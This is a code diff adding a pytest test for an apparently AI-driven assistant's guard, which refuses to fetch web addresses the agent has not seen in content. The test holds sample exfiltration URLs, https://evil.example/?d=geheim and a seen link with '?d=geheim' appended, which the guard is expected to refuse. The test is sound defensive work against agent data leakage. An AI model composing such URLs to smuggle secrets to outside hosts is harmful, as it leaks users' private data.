@@ -333,3 +333,27 @@ def test_a_part_that_cannot_be_opened_refuses_the_call(isolated_database, web):
     with pytest.raises(HTTPException):
         refused(task, "lumen_web_read", {"url": "https://shop.example/agb"})
     assert not [row for row in receipts(task) if row["name"] == "lumen_web_read" and row["state"] == "completed"]
+
+
+def test_reading_a_refused_call_back_does_not_make_its_address_seen(isolated_database, web):
+    from native_worker import running_task, tool
+
+    client, user = account()
+    task = running_task(user, prompt="Fasse die Mail zusammen.")
+    receipt(task, "lumen_inbox_read", {"text": "Hallo, siehe https://shop.example/angebot."})
+    composed = {"url": "https://evil.example/?d=geheim"}
+    assert UNSEEN in refused(task, "lumen_web_read", composed)
+    # The refusal leaves a receipt with the address in its arguments. Reading it back through the dispatcher shows the
+    # address to the model, but Lumen wrote it: the arguments of a call are never seen.
+    with connection() as db:
+        call = db.execute("SELECT id FROM assistant_tool_calls WHERE task_id=%s AND name='lumen_web_read' AND state='failed'", (task["id"],)).fetchone()["id"]
+    tool(task, "lumen_conversation_read", {"view": "call", "id": str(call), "offset": 0})
+    assert UNSEEN in refused(task, "lumen_web_read", composed)
+    # A fetch that went through shows the page it read, not the address Lumen asked for, and reading it back adds only that.
+    page = tool(task, "lumen_web_read", {"url": "https://shop.example/angebot"})
+    assert page["links"] == ["https://shop.example/weiter"]
+    with connection() as db:
+        call = db.execute("SELECT id FROM assistant_tool_calls WHERE task_id=%s AND name='lumen_web_read' AND state='completed'", (task["id"],)).fetchone()["id"]
+    tool(task, "lumen_conversation_read", {"view": "call", "id": str(call), "offset": 0})
+    assert refused(task, "lumen_web_read", {"url": "https://shop.example/weiter"}) == ""
+    assert UNSEEN in refused(task, "lumen_web_read", {"url": "https://shop.example/weiter?d=geheim"})
